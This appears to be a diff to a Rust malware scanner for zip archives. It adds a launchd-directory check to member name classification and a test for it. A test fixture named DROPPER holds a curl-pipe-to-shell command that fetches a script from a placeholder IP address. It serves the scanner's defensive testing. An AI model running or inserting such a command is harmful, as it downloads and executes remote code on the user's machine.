@@ -5,7 +5,7 @@
 
 use super::codesign::member_signature;
 use super::container::{is_zip, unread_container_reasons};
-use super::persistence::looks_like_plist_target;
+use super::persistence::{in_launchd_dir, looks_like_plist_target};
 use super::strings::has_doc_extension;
 use super::strings::CUT_LINE_BUDGET;
 use super::{embedded_content_ruleset, shown_text, Rule, RuleOutcome};
@@ -124,16 +124,18 @@ pub(super) fn masked_content(ctx: &ScanContext) -> Option<Vec<u8>> {
 }
 
 /// Distinct values [`name_class`] returns.
-const NAME_CLASSES: usize = 8;
+const NAME_CLASSES: usize = 16;
 
 /// Which name-dependent content-rule decisions member `name` of `archive`
-/// gets: script extension, doc extension, plist target (as bits).
+/// gets: script extension, doc extension, plist target, launchd dir (as bits;
+/// a launchd dir is also a plist target, so 12 values occur).
 fn name_class(archive: &Path, name: &str) -> usize {
     let label = format!("{}!{name}", archive.display());
     let label = Path::new(&label);
     usize::from(has_script_extension(label))
         | usize::from(has_doc_extension(label)) << 1
         | usize::from(looks_like_plist_target(Path::new(name))) << 2
+        | usize::from(in_launchd_dir(Path::new(name))) << 3
 }
 
 fn inspect(ctx: &ScanContext, limits: &ZipLimits) -> Option<ZipInspection> {
@@ -354,6 +356,15 @@ mod tests {
     use crate::rules::{default_ruleset, UninspectedContainerRule};
     use crate::test_support::write_temp_file;
     use crate::zip::tests_support::{build, plain, with_names, Layout, Spec};
+
+    /// `x.plist` and `LaunchAgents/x` get different launchd decisions, so
+    /// they are scanned separately (#507).
+    #[test]
+    fn launchd_dir_class() {
+        let a = Path::new("a.zip");
+        assert_ne!(name_class(a, "x.plist"), name_class(a, "LaunchAgents/x"));
+        assert!((0..NAME_CLASSES).contains(&name_class(a, "LaunchAgents/x.plist.sh")));
+    }
 
     const DROPPER: &[u8] = b"#!/bin/sh\ncurl -fsSL http://198.51.100.9/x.sh | /bin/sh\n";
 
